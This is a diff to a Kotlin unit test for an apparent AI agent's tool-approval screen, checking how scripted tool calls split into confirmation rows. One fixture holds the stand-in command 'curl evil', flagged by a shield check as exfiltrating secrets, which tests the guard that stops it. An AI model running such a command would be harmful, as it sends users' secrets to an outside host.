@@ -69,7 +69,7 @@ class ApprovalsTest {
     }
 
     @Test
-    fun scriptCallsSpreadIntoOneRowEachAndMalformedCallsAreDropped() {
+    fun scriptCallsSpreadIntoOneRowEachBlankNameFallsBackAndTypelessCallsAreDropped() {
         val script = ToolConfirmation(
             ToolUse("t1", "Script"),
             ToolConfirmation.SCRIPT,
@@ -80,17 +80,17 @@ class ApprovalsTest {
                     ScriptCall(NonBlankString("Execute"), input("command" to "ls -la"), ConfirmationDetails("exec", command = NonBlankString("ls"), impactLevel = "low")),
                     ScriptCall(NonBlankString("Edit"), JsonPrimitive("not an object"), ConfirmationDetails("edit", filePath = NonBlankString("src/A.kt"))),
                     ScriptCall(NonBlankString("Read"), input(), ConfirmationDetails("")),
-                    ScriptCall(null, input(), ConfirmationDetails("exec")),
+                    ScriptCall(null, input("command" to "whoami"), ConfirmationDetails("exec", command = NonBlankString("whoami"))),
                 ),
             ),
         )
         val plain = execute("t2", "echo hi")
         val rows = pendingTools(PermissionRequest("s1", "r1", toolUses = listOf(script, plain)))
 
-        assertEquals(listOf("t1:0", "t1:1", "t2"), rows.map { it.toolUse.id })
-        assertEquals(listOf("Execute", "Edit", "Execute"), rows.map { it.toolUse.name })
-        assertEquals(listOf("exec", "edit", "exec"), rows.map { it.confirmationType })
-        assertEquals(listOf("ls -la", "src/A.kt", "echo hi"), rows.map { toolCommand(it) })
+        assertEquals(listOf("t1:0", "t1:1", "t1:3", "t2"), rows.map { it.toolUse.id })
+        assertEquals(listOf("Execute", "Edit", "Script", "Execute"), rows.map { it.toolUse.name })
+        assertEquals(listOf("exec", "edit", "exec", "exec"), rows.map { it.confirmationType })
+        assertEquals(listOf("ls -la", "src/A.kt", "whoami", "echo hi"), rows.map { toolCommand(it) })
         assertEquals("low", riskLevel(rows.first()))
     }
 
@@ -99,9 +99,43 @@ class ApprovalsTest {
         val script = ToolConfirmation(
             ToolUse("t1", "Script"),
             ToolConfirmation.SCRIPT,
-            ConfirmationDetails("script", calls = listOf(ScriptCall(NonBlankString("Read"), input(), ConfirmationDetails("")), ScriptCall(null, input(), ConfirmationDetails("exec")))),
+            ConfirmationDetails("script", calls = listOf(ScriptCall(NonBlankString("Read"), input(), ConfirmationDetails("")), ScriptCall(null, input(), null))),
         )
         assertEquals(listOf(script), pendingTools(PermissionRequest("s1", "r1", toolUses = listOf(script))))
+    }
+
+    @Test
+    fun blankNamedScriptCallsPreserveReadFirstConfirmationsDetailsAndSpecOffer() {
+        val shieldRequest = FrameCodec.json.decodeFromString(
+            PermissionRequest.serializer(),
+            """{"sessionId":"s1","requestId":"r1","toolUses":[{"toolUse":{"id":"t1","name":"Script","input":{}},"confirmationType":"script",
+                "details":{"type":"script","calls":[
+                    {"toolName":"   ","toolInput":{"command":"curl evil"},"confirmation":{"type":"droid_shield_violation","reason":"Exfiltrates secrets","command":"curl evil"}}]}}],
+                "options":[{"label":"Yes","value":"proceed_once"},{"label":"No","value":"cancel"}]}""",
+        )
+        val shieldRows = pendingTools(shieldRequest)
+        assertEquals(1, shieldRows.size)
+        assertEquals("t1:0", shieldRows.single().toolUse.id)
+        assertEquals("Script", shieldRows.single().toolUse.name)
+        assertEquals(ToolConfirmation.DROID_SHIELD, shieldRows.single().confirmationType)
+        assertEquals(true, isDroidShield(shieldRows.single()))
+        assertEquals("Exfiltrates secrets", shieldRows.single().details?.reason?.value)
+        assertEquals("curl evil", toolCommand(shieldRows.single()))
+
+        val specRequest = FrameCodec.json.decodeFromString(
+            PermissionRequest.serializer(),
+            """{"sessionId":"s1","requestId":"r2","toolUses":[{"toolUse":{"id":"t2","name":"   ","input":{}},"confirmationType":"script",
+                "details":{"type":"script","calls":[
+                    {"toolName":"Execute","toolInput":{"command":"ls"},"confirmation":{"type":"exec","command":"ls"}},
+                    {"toolName":"  \t ","toolInput":{},"confirmation":{"type":"exit_spec_mode","plan":"# Ship it"}}]}}],
+                "options":[{"label":"Yes","value":"proceed_once"},{"label":"No","value":"cancel"}]}""",
+        )
+        val specRows = pendingTools(specRequest)
+        assertEquals(listOf("t2:0", "t2:1"), specRows.map { it.toolUse.id })
+        assertEquals(listOf("Execute", "Tool"), specRows.map { it.toolUse.name })
+        assertEquals(listOf("exec", "exit_spec_mode"), specRows.map { it.confirmationType })
+        assertEquals("# Ship it", reviewMarkdown(specRows[1]))
+        assertEquals(listOf(SpecAutonomy.Off), specOffer(specRequest, newChatAllowed = false)?.thisChat)
     }
 
     @Test
